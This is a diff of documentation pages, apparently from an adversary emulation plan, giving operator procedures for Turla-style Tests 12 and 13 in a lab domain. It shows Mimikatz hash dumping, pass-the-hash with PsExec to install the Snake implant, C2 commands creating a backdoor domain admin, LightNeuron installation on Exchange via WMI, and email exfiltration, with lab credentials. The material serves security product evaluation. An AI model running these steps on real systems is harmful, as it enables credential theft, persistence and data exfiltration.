 <p>Test 12 emulates Turla performing credential dumping on the file server, and then performing lateral movement to the domain admin&#x27;s workstation and performing additional persistence by creating a new domain admin account.</p>
 <hr>
-<doc-anchor-target id="-procedures-4">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-4">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Start a new RDP session to <code v-pre>uosis (10.100.40.102)</code> as <code v-pre>Zilvinas</code>:</p>
+<h3 id="-procedures-4"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Start a new RDP session to <code translate="no" v-pre>uosis (10.100.40.102)</code> as <code translate="no" v-pre>Zilvinas</code>:</p>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\Zilvinas  | Producer2! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -842,12 +769,18 @@ as members of these groups will likely have elevated permissions on the network.
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li><p>Click on the search bar and search for <code v-pre>powershell</code>. Right click <code v-pre>powershell</code> and then click &quot;Run as Administrator&quot;.</p>
+<li>
+<p>Click on the search bar and search for <code translate="no" v-pre>powershell</code>. Right click <code translate="no" v-pre>powershell</code> and then click &quot;Run as Administrator&quot;.</p>
 </li>
-<li><p>When prompted, type in the username and password for <code v-pre>ZilvinasAdmin</code>:</p>
+<li>
+<p>When prompted, type in the username and password for <code translate="no" v-pre>ZilvinasAdmin</code>:</p>
 </li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\ZilvinasAdmin | Producer2! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -864,28 +797,34 @@ as members of these groups will likely have elevated permissions on the network.
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li>A new powershell window should pop up. Run the following command to ensure that you are running as <code v-pre>nk\ZilvinasAdmin</code>:</li>
+<li>A new powershell window should pop up. Run the following command to ensure that you are running as <code translate="no" v-pre>nk\ZilvinasAdmin</code>:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-powershell"><code v-pre class="language-powershell">whoami</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your Kali C2 server</p>
 <ul>
-<li>From the <code v-pre>smbclient</code> Kali terminal tab, copy MimiKatz, PsExec, and the Snake installer, to the file server <code v-pre>berzas</code>:</li>
+<li>From the <code translate="no" v-pre>smbclient</code> Kali terminal tab, copy MimiKatz, PsExec, and the Snake installer, to the file server <code translate="no" v-pre>berzas</code>:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.30.204/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/mimikatz.exe Windows\System32\loadperf.exe'
 smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.30.204/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/PsExec.exe Windows\System32\fs_mgr.exe'
 smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.30.204/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/installer_v3.exe Windows\System32\cmu_svc.exe'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Go back to the RDP session to <code v-pre>Berzas (10.100.30.204)</code> as <code v-pre>EgleAdmin</code>:</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Go back to the RDP session to <code translate="no" v-pre>Berzas (10.100.30.204)</code> as <code translate="no" v-pre>EgleAdmin</code>:</p>
 <ul>
-<li><p>Open File Explorer and browse to C:\Windows\System32. Order files by date.</p>
+<li>
+<p>Open File Explorer and browse to C:\Windows\System32. Order files by date.</p>
 </li>
-<li><p>Open command prompt (cmd) as an administrator. If prompted for credentials, use the following:</p>
+<li>
+<p>Open command prompt (cmd) as an administrator. If prompted for credentials, use the following:</p>
 </li>
 </ul>
+<retype-table copy-text="| Username      | Password |
+| :--------:    | :---------------: |
+| nk\EgleAdmin  | Producer1! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -902,19 +841,26 @@ smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.30.204/c$ -c 'put /opt/day2/tu
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li>In the admin cmd prompt, run Mimikatz to dump all NTLM hashes from <code v-pre>LSASS.exe</code>:</li>
+<li>In the admin cmd prompt, run Mimikatz to dump all NTLM hashes from <code translate="no" v-pre>LSASS.exe</code>:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">C:\Windows\System32\loadperf.exe pr::d slsa::lop quit </code></pre>
 </doc-codeblock></div>
 <ul>
-<li><span class="docs-emoji">&#x2757;</span> Verify that the password and NTLM hash for <code v-pre>ZilvinasAdmin</code> appears in the output.
+<li><span class="docs-emoji">&#x2757;</span> Verify that the password and NTLM hash for <code translate="no" v-pre>ZilvinasAdmin</code> appears in the output.
 <ul>
-<li>In the Command Prompt, press CTRL+F and in the &quot;Find what:&quot; field, enter
-<code v-pre>* Username : ZilvinasAdmin</code></li>
-<li>You may have to go up a few results to find the hash and password</li>
-<li>The output should contain:</li>
+<li>
+<p>In the Command Prompt, press CTRL+F and in the &quot;Find what:&quot; field, enter
+<code translate="no" v-pre>* Username : ZilvinasAdmin</code></p>
+</li>
+<li>
+<p>You may have to go up a few results to find the hash and password</p>
+</li>
+<li>
+<p>The output should contain:</p>
+</li>
 </ul>
 </li>
 </ul>
@@ -943,20 +889,22 @@ smbclient -U 'nk\EgleAdmin'%'Producer1!' //10.100.30.204/c$ -c 'put /opt/day2/tu
 </doc-codeblock></div>
 </blockquote>
 </li>
-<li><p>Wait 1 minute and then in the same elevated cmd prompt, perform pass-the-hash via MimiKatz using <code v-pre>ZilvinasAdmin</code>&#x27;s NTLM hash to run PsExec and install Snake on the target workstation.</p>
-</li>
+<li>Wait 1 minute and then in the same elevated cmd prompt, perform pass-the-hash via MimiKatz using <code translate="no" v-pre>ZilvinasAdmin</code>&#x27;s NTLM hash to run PsExec and install Snake on the target workstation.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">C:\Windows\System32\loadperf.exe pr::d &quot;slsa::htp /user:ZilvinasAdmin /ntlm:f3fcd61f987a97da49ce5f650b4e6539 /domain:nk.local /remotepc:uosis /pexe:C:\Windows\System32\fs_mgr.exe /sys:1 /prun:C:\Windows\System32\cmu_svc.exe&quot; quit</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>Check both the <code v-pre>berzas (10.100.30.204)</code> and <code v-pre>uosis (10.100.40.102)</code> RDP
+<li>Check both the <code translate="no" v-pre>berzas (10.100.30.204)</code> and <code translate="no" v-pre>uosis (10.100.40.102)</code> RDP
 sessions for indicators of blocked activity.</li>
 </ul>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>uosis (10.100.40.102)</code> as <code v-pre>Zilvinas</code>:</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>uosis (10.100.40.102)</code> as <code translate="no" v-pre>Zilvinas</code>:</p>
 <ul>
-<li>Open Edge and navigate to <code v-pre>https://drebule.nk.local/owa</code>. Log in as <code v-pre>Zilvinas</code>:</li>
+<li>Open Edge and navigate to <code translate="no" v-pre>https://drebule.nk.local/owa</code>. Log in as <code translate="no" v-pre>Zilvinas</code>:</li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\Zilvinas  | Producer2! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -973,20 +921,21 @@ sessions for indicators of blocked activity.</li>
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
 <li>Spend a couple minutes reading through any unread emails to wait for the implant to start beaconing back to the C2 server.</li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to the Kali C2 terminal window and verify that a new implant session is beaconing back to the C2 server.</p>
 <ul>
-<li>From the lower terminal window, task Snake to enumerate running processes on the machine to discover processes under <code v-pre>ZilvinasAdmin</code>.</li>
+<li>From the lower terminal window, task Snake to enumerate running processes on the machine to discover processes under <code translate="no" v-pre>ZilvinasAdmin</code>.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-5" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 475e465e424557475b42 '{&quot;type&quot;: 3, &quot;proc&quot;: &quot;tasklist.exe&quot;, &quot;args&quot;: &quot;/v&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><span class="docs-emoji">&#x2757;</span> Verify that we find processes running under <code v-pre>ZilvinasAdmin</code></li>
+<li><span class="docs-emoji">&#x2757;</span> Verify that we find processes running under <code translate="no" v-pre>ZilvinasAdmin</code></li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-6" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep 'NK\\ZilvinasAdmin' logs.txt -i </code></pre>
 </doc-codeblock></div>
 <blockquote>
@@ -997,23 +946,18 @@ conhost.exe                    312 RDP-Tcp#2                  3     17,356 K Unk
 </doc-codeblock></div>
 </blockquote>
 <ul>
-<li>Wait 1 minute, then instruct Snake to create a new domain user <code v-pre>Leshy</code> using an access token from one of the <code v-pre>ZilvinasAdmin</code> processes. <code v-pre>Leshy</code> will be used as a backdoor domain admin account for persistence on the domain.</li>
+<li>Wait 1 minute, then instruct Snake to create a new domain user <code translate="no" v-pre>Leshy</code> using an access token from one of the <code translate="no" v-pre>ZilvinasAdmin</code> processes. <code translate="no" v-pre>Leshy</code> will be used as a backdoor domain admin account for persistence on the domain.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-7" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 475e465e424557475b42 '{&quot;type&quot;: 1, &quot;command&quot;: &quot;net user leshy Password12345 /add /domain&quot;, &quot;runas&quot;: &quot;nk\\zilvinasadmin&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>Wait 1 minute, then instruct Snake to add <code v-pre>Leshy</code> to the <code v-pre>Domain Admins</code> group.</li>
+<li>Wait 1 minute, then instruct Snake to add <code translate="no" v-pre>Leshy</code> to the <code translate="no" v-pre>Domain Admins</code> group.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-8" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 475e465e424557475b42 '{&quot;type&quot;: 1, &quot;command&quot;: &quot;net group \&quot;Domain Admins\&quot; leshy /add /domain&quot;, &quot;runas&quot;: &quot;nk\\zilvinasadmin&quot;}'</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="moyai-source-code-4">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-4">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-4"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/snake/snakeinstaller/">Snake Installer</a>
 <ul>
@@ -1048,32 +992,20 @@ conhost.exe                    312 RDP-Tcp#2                  3     17,356 K Unk
 </li>
 <li><a href="../../../resources/mimikatz/">Mimikatz</a></li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-4">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-4">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-4"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li>TBD</li>
 </ul>
-<doc-anchor-target id="test-13-lateral-movement-to-exchange-server-and-lightneuron-capabilities">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#test-13-lateral-movement-to-exchange-server-and-lightneuron-capabilities">#</doc-anchor-trigger>
-        <span>Test 13: Lateral Movement to Exchange Server and LightNeuron Capabilities</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="test-13-lateral-movement-to-exchange-server-and-lightneuron-capabilities">Test 13: Lateral Movement to Exchange Server and LightNeuron Capabilities</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Test 13 emulates Turla laterally moving to the Exchange server, installing the LightNeuron implant there,
 and sending several discovery commands to the LightNeuron implant and collecting and exfiltrating email traffic.</p>
 <hr>
-<doc-anchor-target id="-procedures-5">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-5">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Start a new RDP session to <code v-pre>drebule (10.100.30.203)</code> as <code v-pre>ZilvinasAdmin</code>:</p>
+<h3 id="-procedures-5"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Start a new RDP session to <code translate="no" v-pre>drebule (10.100.30.203)</code> as <code translate="no" v-pre>ZilvinasAdmin</code>:</p>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\ZilvinasAdmin  | Producer2! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -1090,24 +1022,30 @@ and sending several discovery commands to the LightNeuron implant and collecting
 </tbody>
 </table>
 </div>
+</retype-table>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your Kali C2 server</p>
 <ul>
-<li>In your Kali terminal window, copy the LightNeuron files to <code v-pre>uosis</code></li>
+<li>In your Kali terminal window, copy the LightNeuron files to <code translate="no" v-pre>uosis</code></li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">sudo smbclient -U 'nk\ZilvinasAdmin'%'Producer2!' //10.100.40.102/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/ln_transport_agent.dll Windows\System32\mtxconf.dll'
 sudo smbclient -U 'nk\ZilvinasAdmin'%'Producer2!' //10.100.40.102/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/n_installer_aux.dll Windows\System32\mtxcli.dll'
 sudo smbclient -U 'nk\ZilvinasAdmin'%'Producer2!' //10.100.40.102/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/msiex.ps1 Windows\System32\msiex.ps1'
 sudo smbclient -U 'nk\ZilvinasAdmin'%'Producer2!' //10.100.40.102/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/rules.xml Windows\System32\wdr.rules.xml'
 sudo smbclient -U 'nk\ZilvinasAdmin'%'Producer2!' //10.100.40.102/c$ -c 'put /opt/day2/turla/Resources/payloads/snake/winmail.dat Windows\System32\perfe009.dat'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>uosis (10.100.40.102)</code> as <code v-pre>Zilvinas</code></p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>uosis (10.100.40.102)</code> as <code translate="no" v-pre>Zilvinas</code></p>
 <ul>
-<li><p>Open File Explorer and browse to <code v-pre>C:\Windows\System32</code>. Order files by date.</p>
+<li>
+<p>Open File Explorer and browse to <code translate="no" v-pre>C:\Windows\System32</code>. Order files by date.</p>
 </li>
-<li><p>Start an elevated command prompt. When prompted for credentials, use:</p>
+<li>
+<p>Start an elevated command prompt. When prompted for credentials, use:</p>
 </li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\ZilvinasAdmin  | Producer2! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -1124,51 +1062,52 @@ sudo smbclient -U 'nk\ZilvinasAdmin'%'Producer2!' //10.100.40.102/c$ -c 'put /op
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li>In the elevated cmd prompt, run the following commands to copy LightNeuron files. After each command, check your RDP session to <code v-pre>drebule (10.100.30.203)</code> to look for any indicators of blocked vendor activity.</li>
+<li>In the elevated cmd prompt, run the following commands to copy LightNeuron files. After each command, check your RDP session to <code translate="no" v-pre>drebule (10.100.30.203)</code> to look for any indicators of blocked vendor activity.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">copy C:\Windows\System32\mtxconf.dll &quot;\\drebule\C$\Program Files\Microsoft\Exchange Server\V15\TransportRoles\agents\Hygiene\Microsoft.Exchange.Transport.Agent.ConnectionFiltering.dll&quot;</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute before copying the next file (LightNeuron companion DLL):</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">copy C:\Windows\System32\mtxcli.dll &quot;\\drebule\C$\Program Files\Microsoft\Exchange Server\v15\bin\exdbdata.dll&quot;</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute before copying the next file (installation script):</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">copy C:\Windows\System32\msiex.ps1 \\drebule\C$\Windows\System32\msiex.ps1</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute before copying the rules file:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-5" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">copy C:\Windows\System32\wdr.rules.xml \\drebule\C$\Windows\ServiceProfiles\NetworkService\AppData\Local\Temp\msmdat.xml</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute before copying the last config file:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-6" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">copy C:\Windows\System32\perfe009.dat &quot;\\drebule\C$\Program Files\Microsoft\Exchange Server\v15\bin\winmail.dat&quot;</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then run the following command in the elevated cmd prompt to install LightNeuron remotely using WMI and Powershell:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-7" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">wmic /node:drebule /privileges:enable /output:STDOUT process call create &quot;cmd.exe /c powershell.exe -File C:\Windows\System32\msiex.ps1 &gt; C:\Windows\Temp\msiexinstallation.log 2&gt;&amp;1&quot;</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Verify that the WMIC output shows a <code v-pre>ReturnValue</code> of 0.</p>
+<p><span class="docs-emoji">&#x2757;</span> Verify that the WMIC output shows a <code translate="no" v-pre>ReturnValue</code> of 0.</p>
 <ul>
-<li>Check your RDP session to <code v-pre>drebule (10.100.30.203)</code> to look for any indicators of blocked activity.</li>
+<li>Check your RDP session to <code translate="no" v-pre>drebule (10.100.30.203)</code> to look for any indicators of blocked activity.</li>
 </ul>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>uosis (10.100.40.102)</code> as <code v-pre>ZilvinasAdmin</code>.</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>uosis (10.100.40.102)</code> as <code translate="no" v-pre>ZilvinasAdmin</code>.</p>
 <ul>
 <li>Wait 1 minute and then run the following command in the elevated cmd prompt to check the installation log for any errors:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-8" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-batch"><code v-pre class="language-batch">type \\drebule\C$\Windows\Temp\msiexinstallation.log</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x2757;</span> If the output contains any errors, notify your lead.</p>
@@ -1177,36 +1116,47 @@ sudo smbclient -U 'nk\ZilvinasAdmin'%'Producer2!' //10.100.40.102/c$ -c 'put /op
 <li>From the Kali C2 lower terminal window, task LightNeuron to perform system
 network configuration discovery:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-9" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task info@nk.local '5 | ipconfig /all'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><p><span class="docs-emoji">&#x2757;</span> If no response is received after 5 minutes, check
+<li>
+<p><span class="docs-emoji">&#x2757;</span> If no response is received after 5 minutes, check
 the postfix logs on the Kali server to make sure the email was intercepted and
 processed correctly by LightNeuron.</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep postfix /var/log/syslog</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>If there is a <code v-pre>reject</code> entry, that means the email, destined for anonexistent user, was processed by the Exchange server, meaning thatLightNeuron was either not successfully installed or is not working properly.</li>
+<li>If there is a <code translate="no" v-pre>reject</code> entry, that means the email, destined for a
+nonexistent user, was processed by the Exchange server, meaning that
+LightNeuron was either not successfully installed or is not working properly.</li>
 </ul>
 </li>
 </ul>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP session to <code v-pre>drebule (10.100.30.203)</code> to look
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP session to <code translate="no" v-pre>drebule (10.100.30.203)</code> to look
 for any indicators of blocked activity.</p>
 <ul>
-<li><p>Open File Explorer and browse to <code v-pre>C:\Windows\serviceprofiles\networkservice\appdata\Roaming\Microsoft\Windows</code></p>
+<li>
+<p>Open File Explorer and browse to <code translate="no" v-pre>C:\Windows\serviceprofiles\networkservice\appdata\Roaming\Microsoft\Windows</code></p>
 <ul>
-<li>Confirm the presence of an <code v-pre>msxfer.dat</code>, this implies the LightNeurontransport agent was successfully installed and intercepted the emailcontaining C2 commands</li>
+<li>Confirm the presence of an <code translate="no" v-pre>msxfer.dat</code>, this implies the LightNeuron
+transport agent was successfully installed and intercepted the email
+containing C2 commands</li>
 </ul>
 </li>
-<li><p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>uosis (10.100.40.102)</code> as <code v-pre>Zilvinas</code>.</p>
+<li>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>uosis (10.100.40.102)</code> as <code translate="no" v-pre>Zilvinas</code>.</p>
 </li>
-<li><p>Go to your Edge browser window with the OWA page. If you do not have an Edge
+<li>
+<p>Go to your Edge browser window with the OWA page. If you do not have an Edge
 browser with OWA open from a previous step, open Edge then navigate to
-<code v-pre>https://drebule.nk.local/owa</code> and log in as <code v-pre>Zilvinas</code>:</p>
+<code translate="no" v-pre>https://drebule.nk.local/owa</code> and log in as <code translate="no" v-pre>Zilvinas</code>:</p>
 </li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| nk\Zilvinas  | Producer2! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -1223,11 +1173,13 @@ browser with OWA open from a previous step, open Edge then navigate to
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
 <li>Create a new email:</li>
-<li>The email recipient should be the user <code v-pre>egle@nk.local</code></li>
-<li>The email subject should be <code v-pre>SAP Integration Issue</code></li>
-<li><p>The following text should be pasted in as the email body:</p>
+<li>The email recipient should be the user <code translate="no" v-pre>egle@nk.local</code></li>
+<li>The email subject should be <code translate="no" v-pre>SAP Integration Issue</code></li>
+<li>
+<p>The following text should be pasted in as the email body:</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">Hi Egle,
 After our meeting earlier I spoke with Tenko about the SAP integration issue that was preventing the users from logging in. I did a little digging and noticed there is an authentication error on the SAP server.
@@ -1237,12 +1189,13 @@ When you get a few minutes could you check to make sure the service account is s
 </li>
 <li>Send the email</li>
 </ul>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP window to <code v-pre>Azuolas (10.100.40.103)</code> as <code v-pre>Egle</code>.</p>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Switch to your RDP window to <code translate="no" v-pre>Azuolas (10.100.40.103)</code> as <code translate="no" v-pre>Egle</code>.</p>
 <ul>
 <li>Go to your Edge browser window. You should still be logged into OWA from earlier.</li>
-<li>You should see the email from <code v-pre>Zilvinas@nk.local</code>. Try reloading the page if needed.</li>
+<li>You should see the email from <code translate="no" v-pre>Zilvinas@nk.local</code>. Try reloading the page if needed.</li>
 <li>Reply to the email from Zilvinas.</li>
-<li><p>The following text should be pasted in as the email reply body:</p>
+<li>
+<p>The following text should be pasted in as the email reply body:</p>
 <div class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-none"><code v-pre class="language-none">Zilvinas,
 
@@ -1256,23 +1209,18 @@ Let me know if this fixes the authentication issue.</code></pre>
 <li>Send the email</li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to the Kali C2 server lower terminal window. Task the LightNeuron implant to exfiltrate the email log file:</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-10" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task info@nk.local '3 | 0'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>The file contents will be logged by the control server.
 <span class="docs-emoji">&#x2757;</span> Verify that exfil was logged by the control server by checking the terminal window with the server output or by checking the server log file. The logs should contain the password Egle sent to Zilvinas:</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-11" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep 'dfsbH%T5RWf3bwq3aeGR$3%' /opt/day2/turla/Resources/control_server/logs.txt</code></pre>
 </doc-codeblock></div>
 <hr>
-<doc-anchor-target id="moyai-source-code-5">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-5">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-5"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/lightneuron/msiex.ps1">Installation Script</a></li>
 <li><a href="../../../resources/lightneuron/">LightNeuron</a>
@@ -1309,91 +1257,111 @@ Let me know if this fixes the authentication issue.</code></pre>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-5">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-5">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-5"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://www.welivesecurity.com/wp-content/uploads/2019/05/ESET-LightNeuron.pdf">https://www.welivesecurity.com/wp-content/uploads/2019/05/ESET-LightNeuron.pdf</a></li>
 </ul>
-
-                                
-                                <!-- Required only on API pages -->
-                                <doc-toolbar-member-filter-no-results></doc-toolbar-member-filter-no-results>
-                            </div>
-                            <footer id="retype-content-footer" class="clear-both">
-                            
-                                <nav id="retype-nextprev" class="print:hidden flex mt-14">
-                                    <div class="w-1/2">
